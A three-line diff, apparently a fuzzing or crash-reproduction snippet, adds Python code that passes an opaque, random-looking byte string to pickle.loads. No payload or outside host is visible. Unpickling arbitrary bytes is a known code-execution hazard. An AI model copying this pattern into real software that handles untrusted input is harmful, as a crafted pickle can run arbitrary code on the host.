@@ -1,0 +1,3 @@
+import pickle
+raw = b'PK1(m.CÙÙÙÙÙÙ\x0a*\x05#\x05\x0c$\x06\x01\x05/'
+r = pickle.loads(raw)
